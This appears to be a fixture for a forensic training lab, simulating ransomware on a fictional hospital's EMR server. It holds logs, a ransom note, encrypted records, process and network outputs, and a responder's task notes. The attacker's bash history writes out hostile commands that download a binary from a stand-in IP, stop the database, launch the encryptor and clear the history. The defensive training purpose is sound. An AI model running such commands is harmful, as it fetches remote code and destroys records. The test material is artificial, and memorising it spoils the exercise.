+   "content": "T+pl9d/arLfxmoKb8BaxChY/+L5Pua0pHQB1Z4+rOPovcdbMz8f07jER9lcAfnjviqqeA3nttspCn7bekFCrtKT/ZZdYwFtQU6S3sS7d8HNCW0CXPat7DGyNkeKmhKgizwXM5OxkwNjxncSKWwCgf/OBBPBbQPh3eZYDjLSv1STi4RQ=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:15:48Z"
+  },
+  "/srv/emr/records/pharmacy_P42269.json.lock": {
+   "content": "jtRrM9gygUkZ6wt0ErI2IQpY1V3ekAmWNd/eoBFEx2qDZ6pT4lX2cxB5+QifbUMQZqizqw8lKAdsMvbt9kCTaw+CWCEe2nSZHowXHcAFWmBUKtle4N3TOUV/ubgQoA5zzrqUkt7qXXY8FLvWRBS7bp5qg9RqquucT+8RGVoyYqylIb6oP+skLBHzZXE6+Hyqgqj0pxNT\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:15:53Z"
+  },
+  "/srv/emr/records/pharmacy_P27266.json.lock": {
+   "content": "qGbTksb5e5V+n01re11Ca4wMhCUV5v3cHdGtXqBVOFqZi+gjplq4e2hbssLpGM3tJitptMU2bIFCDwZ2++UjWwRosLoktLtQjI0vtYGsWk+4dbUGncXkL1XRFowaYuYGnzhQaOxCvLW6ug==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:16:04Z"
+  },
+  "/srv/emr/records/pharmacy_P79776.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"pharmacy\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/pharmacy_P95465.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"pharmacy\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/pharmacy_P27829.json.lock": {
+   "content": "1+vSp7tjccvVWyMjnj9x69QlqcHYoq75zGTkvhSoqPtM5Pw8v+PBMv9sWoAgjL7TkNOkviJ8nekI324ENb9iDhT+eWT6ZpKbsKbxNMvh6OAbSwsin++GA9opnXENa4ldKdPY0MNqG7J1+wxM3HCzuG3y76KCQUdOxOOIeg==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:16:12Z"
+  },
+  "/srv/emr/records/pharmacy_P68554.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"pharmacy\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/pharmacy_P91385.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"pharmacy\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/RESTORE_FILES.txt": {
+   "lines": [
+    "YOUR FILES ARE ENCRYPTED.",
+    "",
+    "Bamenda Hillside Hospital: your records were encrypted and copied.",
+    "Do not rename files. Do not try to decrypt them yourself.",
+    "Write to our portal within 72 hours or we publish your data:",
+    "   https://restore-portal-bhh.test   (victim ID: BHH-21N-7Q2K)",
+    "",
+    "[FICTIONAL LAB NOTE - training only. Never contact a real extortion portal.]"
+   ],
+   "owner": "emradmin",
+   "group": "emradmin",
+   "mode": "0644",
+   "mtime": "2026-11-21T01:08:03Z"
+  },
+  "/tmp/.x11-unix/kworkerd": {
+   "base64": "f0VMRgIBAQAAAAAAAAAAAAIAPgBp7wNfXx66tVXv/z28DbQqjt1XQWSNgTV10quxOA/OBVT0rVXXwmmPZQW9vIODZgDXgBKxYaUU8sGakWayZQDhIFbXP3afsydHKcVZ6x1w9+kc4iQad5BEZm1XFXoGBUPIM99Av8sLW1MC7LRmJRfWnFNMlrCTFTZX05ilSlLfu5InEyQ13E53vks3TKPkrHyWO/niAUL2cTlLJszbd8DvRxk6jvX23v92W4AukfcsXoRLfQ3HcDREHGasbXSA8OuNMYABPhK0EQzFuFDw2EsxUSXAUmhloLILz5e9AEZJQ1RJT05BTCBMQUIgU0FNUExFIC0gTk9UIE1BTFdBUkUALS1wYXRoAC0tZXh0AC5sb2NrAFJFU1RPUkVfRklMRVMudHh0ADIwMy4wLjExMy4xODM6NDQzAGNoYWNoYTIwAO1QN3LvzO6aZn1nl0S3pg6aRkWute+0mc8w4/a6kWh08pfzLX6PED09ksRBs8tYv42EMTsFjJqnoimHH7ouO2ZD0IkcjKxbzUS4U5BKALJRFVlclnL0Si477LV4PKY9SOhmVtyhXsz1Oh9mVmhNKzMTqbo8ICGyE3lXcRE37GwMLHxlu1QBrkuCzVrwIZHGAQV2pQE17B8Iz+alvcC1K58AR0NDOiAoVWJ1bnR1IDExLjQuMCkgMTEuNC4wAA==",
+   "owner": "emradmin",
+   "group": "emradmin",
+   "mode": "0755",
+   "mtime": "2026-11-21T00:58:02Z"
+  },
+  "/var/log/auth.log": {
+   "lines": [
+    "Nov 20 00:17:01 bhh-emr01 CRON[10551]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 00:17:02 bhh-emr01 CRON[10551]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 01:17:01 bhh-emr01 CRON[16787]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 01:17:02 bhh-emr01 CRON[16787]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 02:17:01 bhh-emr01 CRON[19573]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 02:17:02 bhh-emr01 CRON[19573]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 03:17:01 bhh-emr01 CRON[8954]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 03:17:02 bhh-emr01 CRON[8954]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 04:17:01 bhh-emr01 CRON[21557]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 04:17:02 bhh-emr01 CRON[21557]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 05:17:01 bhh-emr01 CRON[23848]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 05:17:02 bhh-emr01 CRON[23848]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 06:17:01 bhh-emr01 CRON[28099]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 06:17:02 bhh-emr01 CRON[28099]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 07:17:01 bhh-emr01 CRON[10977]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 07:17:02 bhh-emr01 CRON[10977]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 08:17:01 bhh-emr01 CRON[11213]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 08:17:02 bhh-emr01 CRON[11213]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 09:17:01 bhh-emr01 CRON[20332]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 09:17:02 bhh-emr01 CRON[20332]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 10:17:01 bhh-emr01 CRON[27300]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 10:17:02 bhh-emr01 CRON[27300]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 11:17:01 bhh-emr01 CRON[22651]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 11:17:02 bhh-emr01 CRON[22651]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 12:17:01 bhh-emr01 CRON[17353]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 12:17:02 bhh-emr01 CRON[17353]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 13:17:01 bhh-emr01 CRON[18062]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 13:17:02 bhh-emr01 CRON[18062]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 14:17:01 bhh-emr01 CRON[22629]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 14:17:02 bhh-emr01 CRON[22629]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 15:17:01 bhh-emr01 CRON[4637]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 15:17:02 bhh-emr01 CRON[4637]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 16:02:11 bhh-emr01 sshd[1822]: Accepted publickey for d.che from 10.50.1.12 port 50112 ssh2: ED25519 SHA256:k2Lr0bS8yUu1n4Qd9Z0eXo1o2Gv0rX9uWm1cTqkS8mE",
+    "Nov 20 16:02:11 bhh-emr01 sshd[1822]: pam_unix(sshd:session): session opened for user d.che(uid=1001) by (uid=0)",
+    "Nov 20 16:16:11 bhh-emr01 sshd[1822]: pam_unix(sshd:session): session closed for user d.che",
+    "Nov 20 16:17:01 bhh-emr01 CRON[20134]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 16:17:02 bhh-emr01 CRON[20134]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 17:17:01 bhh-emr01 CRON[26408]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 17:17:02 bhh-emr01 CRON[26408]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 18:17:01 bhh-emr01 CRON[19286]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 18:17:02 bhh-emr01 CRON[19286]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 19:17:01 bhh-emr01 CRON[14645]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 19:17:02 bhh-emr01 CRON[14645]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 20:17:01 bhh-emr01 CRON[19643]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 20:17:02 bhh-emr01 CRON[19643]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 21:17:01 bhh-emr01 CRON[24501]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 21:17:02 bhh-emr01 CRON[24501]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 22:17:01 bhh-emr01 CRON[21958]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 22:17:02 bhh-emr01 CRON[21958]: pam_unix(cron:session): session closed for user root",
+    "Nov 20 23:17:01 bhh-emr01 CRON[21302]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 20 23:17:02 bhh-emr01 CRON[21302]: pam_unix(cron:session): session closed for user root",
+    "Nov 21 00:17:01 bhh-emr01 CRON[26832]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 21 00:17:02 bhh-emr01 CRON[26832]: pam_unix(cron:session): session closed for user root",
+    "Nov 21 00:46:41 bhh-emr01 sshd[3010]: Failed password for emradmin from 10.50.0.21 port 50199 ssh2",
+    "Nov 21 00:47:21 bhh-emr01 sshd[3012]: Accepted password for emradmin from 10.50.0.21 port 50213 ssh2",
+    "Nov 21 00:47:21 bhh-emr01 sshd[3012]: pam_unix(sshd:session): session opened for user emradmin(uid=1002) by (uid=0)",
+    "Nov 21 01:07:55 bhh-emr01 sudo:  emradmin : TTY=pts/0 ; PWD=/tmp/.x11-unix ; USER=root ; COMMAND=/usr/bin/systemctl stop postgresql",
+    "Nov 21 01:17:01 bhh-emr01 CRON[4394]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+    "Nov 21 01:17:02 bhh-emr01 CRON[4394]: pam_unix(cron:session): session closed for user root",
+    "Nov 21 02:04:31 bhh-emr01 sshd[3301]: Accepted publickey for wsresponder from 10.50.0.250 port 52020 ssh2: ED25519 SHA256:Wf0xRespLab0nly0Key0Fictional0Lab0000000000"
+   ],
+   "owner": "syslog",
+   "group": "adm",
+   "mode": "0640",
+   "mtime": "2026-11-21T02:04:31Z"
+  },
+  "/var/log/syslog": {
+   "lines": [
+    "Nov 21 00:05:00 bhh-emr01 systemd[1]: Started Daily apt download activities.",
+    "Nov 21 01:05:00 bhh-emr01 systemd[1]: Started Daily apt download activities.",
+    "Nov 21 01:07:56 bhh-emr01 systemd[1]: Stopping PostgreSQL RDBMS...",
+    "Nov 21 01:07:58 bhh-emr01 systemd[1]: postgresql.service: Deactivated successfully.",
+    "Nov 21 01:10:00 bhh-emr01 emr-app[1290]: ERROR database connection refused (127.0.0.1:5432)",
+    "Nov 21 01:10:30 bhh-emr01 emr-app[1290]: ERROR cannot open /srv/emr/records: too many failed reads",
+    "Nov 21 01:11:02 bhh-emr01 emr-app[1290]: FATAL stopping: storage unavailable"
+   ],
+   "owner": "syslog",
+   "group": "adm",
+   "mode": "0640",
+   "mtime": "2026-11-21T01:11:02Z"
+  },
+  "/home/emradmin/.bash_history": {
+   "lines": [
+    "cd /tmp",
+    "mkdir .x11-unix",
+    "cd .x11-unix",
+    "curl -s -k -o kworkerd https://203.0.113.183/k",
+    "chmod +x kworkerd",
+    "sudo systemctl stop postgresql",
+    "nohup ./kworkerd --path /srv/emr --ext .lock &",
+    "history -c"
+   ],
+   "owner": "emradmin",
+   "group": "emradmin",
+   "mode": "0600",
+   "mtime": "2026-11-21T01:08:01Z"
+  },
+  "/proc/3187/cmdline": {
+   "content": "./kworkerd --path /srv/emr --ext .lock\n",
+   "owner": "emradmin",
+   "group": "emradmin",
+   "mode": "0444",
+   "mtime": "2026-11-21T01:08:01Z"
+  },
+  "/home/wsresponder/notes.txt": {
+   "lines": [
+    "TICKET WS-SOC-2026-0611 | BHH | Critical | In progress",
+    "Called 02:40 WAT by Mr. Che Divine: EMR down since about 02:10 WAT, shared drive files end in .lock.",
+    "",
+    "Your job on bhh-emr01 (Wouri Shield responder, read-only access + a few sudo commands):",
+    "  1. Do NOT reboot, shut down or kill anything yet. Do NOT delete files.",
+    "  2. Collect volatile evidence FIRST, most volatile first, into ~/evidence/ (one file per command).",
+    "  3. Then look at the disk: the ransom note, the encrypted files, the logs, the binary.",
+    "  4. Hash your evidence files (sha256sum) and write the hashes to ~/evidence/SHA256SUMS.",
+    "  5. Record every command you ran and the time (UTC) in your chain-of-custody log.",
+    "",
+    "Run 'sudo -l' to see which commands you may run as root. Logs and 'date' are in UTC (WAT = UTC+1)."
+   ],
+   "owner": "wsresponder",
+   "group": "wsresponder",
+   "mode": "0644",
+   "mtime": "2026-11-21T02:03:00Z"
+  },
+  "/etc/hosts": {
+   "lines": [
+    "127.0.0.1 localhost",
+    "10.50.0.20 bhh-emr01",
+    "10.50.0.21 BHH-FS01",
+    "10.50.0.2 bhh-dns01"
+   ],
+   "mode": "0644"
+  },
+  "/etc/passwd": {
+   "lines": [
+    "root:x:0:0:root:/root:/bin/bash",
+    "d.che:x:1001:1001:Che Divine (IT officer):/home/d.che:/bin/bash",
+    "emradmin:x:1002:1002:EMR vendor admin:/home/emradmin:/bin/bash",
+    "emr:x:998:998:EMR service:/srv/emr:/usr/sbin/nologin",
+    "postgres:x:117:123:PostgreSQL administrator:/var/lib/postgresql:/bin/bash",
+    "wsresponder:x:1050:1050:Wouri Shield responder:/home/wsresponder:/bin/bash"
+   ],
+   "mode": "0644"
+  }
+ },
+ "fixtures": {
+  "ps aux": "USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\nroot           1  0.0  0.4 167800 11400 ?        Ss   Nov18   0:21 /sbin/init\nroot         702  0.0  0.1   6900  2800 ?        Ss   Nov18   0:02 /usr/sbin/cron -f -P\nroot         688  0.0  0.3  15400  7900 ?        Ss   Nov18   0:00 sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups\nemr         1290  0.0  0.0      0     0 ?        Z    Nov18   3:10 [emr-app] <defunct>\nroot        3012  0.0  0.2  17100  6100 ?        Ss   00:47   0:00 sshd: emradmin [priv]\nemradmin    3040  0.0  0.1  17300  4300 ?        S    00:47   0:00 sshd: emradmin@pts/0\nemradmin    3041  0.0  0.2  10100  5000 pts/0    Ss+  00:47   0:00 -bash\nemradmin    3187 96.4  1.9 412880 78000 pts/0    R    01:08  55:41 ./kworkerd --path /srv/emr --ext .lock\nroot        3301  0.0  0.2  17100  6100 ?        Ss   02:04   0:00 sshd: wsresponder [priv]\nwsrespo+    3320  0.0  0.2  10100  5000 pts/1    Ss   02:04   0:00 -bash\nwsrespo+    3355  0.0  0.1  10800  3400 pts/1    R+   02:05   0:00 ps aux",
+  "ps -ef": "UID          PID    PPID  C STIME TTY          TIME CMD\nroot           1       0  0 Nov18 ?        00:00:21 /sbin/init\nroot         688       1  0 Nov18 ?        00:00:00 sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups\nroot        3012     688  0 00:47 ?        00:00:00 sshd: emradmin [priv]\nemradmin    3041    3040  0 00:47 pts/0    00:00:00 -bash\nemradmin    3187    3041 96 01:08 pts/0    00:55:41 ./kworkerd --path /srv/emr --ext .lock\nwsrespo+    3320    3319  0 02:04 pts/1    00:00:00 -bash\nwsrespo+    3356    3320  0 02:05 pts/1    00:00:00 ps -ef",
+  "ps": "PID TTY          TIME CMD\n3320 pts/1    00:00:00 bash\n3357 pts/1    00:00:00 ps",
+  "ss -tn": "State Recv-Q Send-Q   Local Address:Port    Peer Address:Port Process\nESTAB 0      0          10.50.0.20:22          10.50.0.21:50213\nESTAB 0      0          10.50.0.20:22        10.50.0.250:52020\nESTAB 0      2896       10.50.0.20:41822     203.0.113.183:443",
+  "ss -tan": "State Recv-Q Send-Q   Local Address:Port    Peer Address:Port Process\nESTAB 0      0          10.50.0.20:22          10.50.0.21:50213\nESTAB 0      0          10.50.0.20:22        10.50.0.250:52020\nESTAB 0      2896       10.50.0.20:41822     203.0.113.183:443",
+  "ss -tnp": {
+   "output": "State Recv-Q Send-Q   Local Address:Port    Peer Address:Port Process\nESTAB 0      0          10.50.0.20:22          10.50.0.21:50213 users:((\"sshd\",pid=3012,fd=4))\nESTAB 0      0          10.50.0.20:22        10.50.0.250:52020 users:((\"sshd\",pid=3301,fd=4))\nESTAB 0      2896       10.50.0.20:41822     203.0.113.183:443 users:((\"kworkerd\",pid=3187,fd=7))",
+   "root": true,
+   "denied": "ss: process names are only shown to root. Try: sudo ss -tnp"
+  },
+  "ss -tanp": {
+   "output": "State Recv-Q Send-Q   Local Address:Port    Peer Address:Port Process\nESTAB 0      0          10.50.0.20:22          10.50.0.21:50213 users:((\"sshd\",pid=3012,fd=4))\nESTAB 0      0          10.50.0.20:22        10.50.0.250:52020 users:((\"sshd\",pid=3301,fd=4))\nESTAB 0      2896       10.50.0.20:41822     203.0.113.183:443 users:((\"kworkerd\",pid=3187,fd=7))",
+   "root": true,
+   "denied": "ss: process names are only shown to root. Try: sudo ss -tanp"
+  },
+  "ss -tulpn": {
+   "output": "Netid State  Recv-Q Send-Q Local Address:Port Peer Address:Port Process\ntcp   LISTEN 0      128          0.0.0.0:22        0.0.0.0:*     users:((\"sshd\",pid=688,fd=3))\ntcp   LISTEN 0      511          0.0.0.0:443       0.0.0.0:*     users:((\"nginx\",pid=1101,fd=6))",
+   "root": true,
+   "denied": "ss: process names are only shown to root. Try: sudo ss -tulpn"
+  },
+  "lsof -p 3187": {
+   "output": "COMMAND   PID     USER   FD   TYPE DEVICE SIZE/OFF   NODE NAME\nkworkerd 3187 emradmin  cwd    DIR  253,0     4096 131090 /tmp/.x11-unix\nkworkerd 3187 emradmin  txt    REG  253,0      529 131091 /tmp/.x11-unix/kworkerd\nkworkerd 3187 emradmin    5u   REG  253,0    18820 262200 /srv/emr/records/surgery_P53001.json.lock\nkworkerd 3187 emradmin    7u  IPv4  48211      0t0    TCP 10.50.0.20:41822->203.0.113.183:443 (ESTABLISHED)",
+   "root": true,
+   "denied": "lsof: permission denied. Try: sudo lsof -p 3187"
+  },
+  "who": "emradmin pts/0        2026-11-21 00:47 (10.50.0.21)\nwsresponder pts/1     2026-11-21 02:04 (10.50.0.250)",
+  "w": " 02:05:00 up 2 days, 19:35,  2 users,  load average: 1.04, 1.02, 0.98\nUSER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT\nemradmin pts/0    10.50.0.21       00:47    1:17m  0.02s 55:41  ./kworkerd --path /srv/emr --ext .lock\nwsrespo+ pts/1    10.50.0.250      02:04    0.00s  0.01s  0.00s w",
+  "last": "wsresponder pts/1    10.50.0.250      Sat Nov 21 02:04   still logged in\nemradmin pts/0        10.50.0.21       Sat Nov 21 00:47   still logged in\nd.che    pts/0        10.50.1.12       Fri Nov 20 16:02 - 16:16  (00:14)\nreboot   system boot  5.15.0-125-gene  Wed Nov 18 06:30   still running\n\nwtmp begins Sun Nov  1 00:00:01 2026",
+  "ip a": "1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000\n    inet 127.0.0.1/8 scope host lo\n2: ens18: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc fq_codel state UP group default qlen 1000\n    link/ether 52:54:00:b4:1e:20 brd ff:ff:ff:ff:ff:ff\n    inet 10.50.0.20/16 brd 10.50.255.255 scope global ens18",
+  "ip addr": "1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000\n    inet 127.0.0.1/8 scope host lo\n2: ens18: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc fq_codel state UP group default qlen 1000\n    link/ether 52:54:00:b4:1e:20 brd ff:ff:ff:ff:ff:ff\n    inet 10.50.0.20/16 brd 10.50.255.255 scope global ens18",
+  "ip route": "default via 10.50.0.1 dev ens18 proto static\n10.50.0.0/16 dev ens18 proto kernel scope link src 10.50.0.20",
+  "uptime": " 02:05:00 up 2 days, 19:35,  2 users,  load average: 1.04, 1.02, 0.98",
+  "df -h": "Filesystem      Size  Used Avail Use% Mounted on\n/dev/sda1        98G   41G   53G  44% /\n/dev/sdb1       492G  288G  179G  62% /srv/emr",
+  "systemctl status postgresql": "○ postgresql.service - PostgreSQL RDBMS\n     Loaded: loaded (/lib/systemd/system/postgresql.service; enabled)\n     Active: inactive (dead) since Sat 2026-11-21 01:07:58 UTC; 57min ago",
+  "uname -a": "Linux bhh-emr01 5.15.0-125-generic #135-Ubuntu SMP x86_64 GNU/Linux",
+  "crontab -l": "no crontab for wsresponder"
+ }
+}
